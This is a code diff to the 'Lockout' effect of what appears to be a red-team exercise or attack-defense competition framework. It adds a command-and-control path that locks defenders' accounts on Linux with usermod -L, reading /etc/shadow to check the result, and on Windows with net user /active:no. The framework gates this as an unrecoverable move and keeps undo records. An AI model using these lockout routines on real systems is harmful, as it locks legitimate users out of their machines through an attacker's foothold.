@@ -50,6 +50,8 @@ class Lockout(Effect):
         "users": {"type": "list",
                   "desc": "specific accounts to lock (default: the box's blue login "
                           "accounts — intel's credlist plus the box account)"},
+        "access": {"type": "enum", "choices": ["ssh", "c2"],
+                   "desc": "execution path: ssh foothold (default) or the live C2 channel"},
     }
     tags = frozenset({"endgame", "unrecoverable"})
     needs = {"foothold": True, "root": False, "c2": False, "os": "any"}
@@ -76,6 +78,8 @@ class Lockout(Effect):
         if not policy.unrecoverable_unlocked():
             raise PolicyError("lockout is an unrecoverable move — locked until the "
                               "second half or the tier that unlocks it")
+        if (params.get("access") or "ssh") == "c2" and ctx.c2 is None:
+            raise PolicyError("C2 access requested but no C2 client is available")
 
         users, why = self._plan(ctx, ip, params)
         if not users:
@@ -146,8 +150,12 @@ class Lockout(Effect):
         users, why = self._plan(ctx, ip, params)
         if not users:
             return Result(False, why)
-        status, why = (self._windows(ctx, ip, fh, users) if windows
-                       else self._linux(ctx, ip, fh, users))
+        if (params.get("access") or "ssh") == "c2":
+            status, why = (self._windows_c2(ctx, ip, users) if windows
+                           else self._linux_c2(ctx, ip, users))
+        else:
+            status, why = (self._windows(ctx, ip, fh, users) if windows
+                           else self._linux(ctx, ip, fh, users))
         if status is None:
             # The lock commands may or may not have landed (the read-back is what failed), so the undo recipe still goes in — an `usermod -U` / `/active:yes` on an account that was never locked is a no-op.
             restore, artifact = self._records(ip, users, users, windows)
@@ -171,6 +179,30 @@ class Lockout(Effect):
             return None, (f"could not read the lock state back on {ip} (rc={rc}): "
                           f"{(err or out or '').strip()[:200]}")
         return status, ""
+
+    def _linux_c2(self, ctx, ip, users):
+        add = "; ".join(f"usermod -L {shlex.quote(u)} 2>/dev/null" for u in users)
+        read = ("for u in " + " ".join(shlex.quote(u) for u in users) + "; do "
+                "h=$(grep \"^$u:\" /etc/shadow 2>/dev/null | cut -d: -f2); "
+                "if [ -z \"$h\" ]; then echo \"N $u\"; "
+                "else case \"$h\" in \\!*|\\**) echo \"L $u\";; *) echo \"U $u\";; "
+                "esac; fi; done")
+        status = parse_status(self._via_channel(ctx, ip, f"{add}; {read}"))
+        if status:
+            return status, ""
+        return None, f"lockout via C2 produced no status on {ip}"
+
+    def _windows_c2(self, ctx, ip, users):
+        add = "; ".join(f"net user {u} /active:no" for u in users)
+        listing = ", ".join("'" + u + "'" for u in users)
+        read = (f"foreach ($u in @({listing})) {{ "
+                "$x = Get-LocalUser -Name $u -ErrorAction SilentlyContinue; "
+                "if (-not $x) { 'N ' + $u } elseif ($x.Enabled) { 'U ' + $u } "
+                "else { 'L ' + $u } }")
+        status = parse_status(self._via_channel(ctx, ip, f"{add}; {read}"))
+        if status:
+            return status, ""
+        return None, f"lockout via C2 produced no status on {ip}"
 
     def _windows(self, ctx, ip, fh, users):
         add = "; ".join(f"net user {u} /active:no" for u in users)
